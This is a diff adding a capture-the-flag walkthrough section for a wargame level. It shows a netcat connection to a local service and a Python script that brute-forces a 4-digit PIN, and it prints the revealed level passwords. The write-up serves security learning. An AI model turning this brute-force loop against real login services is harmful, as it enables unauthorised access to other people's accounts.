@@ -603,4 +603,54 @@ cat /tmp/password.txt
 **Password:** `hVQMk3lJNsmQ7VF3ubyrNNBom7BOgVXv`
 
 
+## Level 24 → 25 — Brute-Force Attack
+
+**Objective:** Retrieve the password for `bandit25` by brute-forcing a secret 4-digit PIN required by a service listening on port `30002`.
+
+**Connecting to the service:**
+
+```bash
+nc localhost 30002
+```
+
+The service requires the current `bandit24` password and a 4-digit PIN, separated by a space.
+
+**Creating the Python brute-forcer:**
+
+```python
+import socket
+
+HOST = "localhost"
+PORT = 30002
+PASSWORD = "hVQMk3lJNsmQ7VF3ubyrNNBom7BOgVXv"
+
+with socket.create_connection((HOST, PORT)) as s:
+    print(s.recv(4096).decode())
+
+    for pin in range(10000):
+        attempt = f"{PASSWORD} {pin:04d}\n"
+        s.sendall(attempt.encode())
+
+        response = s.recv(4096).decode()
+
+        if "Wrong" not in response:
+            print(f"[+] PIN found: {pin:04d}")
+            print(response)
+            break
+```
+
+The script tests all 10,000 possible PINs (`0000`–`9999`) over a single TCP connection.
+
+**Executing the script:**
+
+```bash
+python3 bruteforcer.py
+```
+
+The correct PIN was `1141`, and the service returned the next level's password.
+
+<img width="1407" height="822" alt="image" src="https://github.com/user-attachments/assets/0a32f670-4333-4ce4-bca8-1cf73c1fafcc" />
+
+**Password:** `SoHfqMOEqIX2IYKVciZxvgpR9a2Djx4P`
+
 
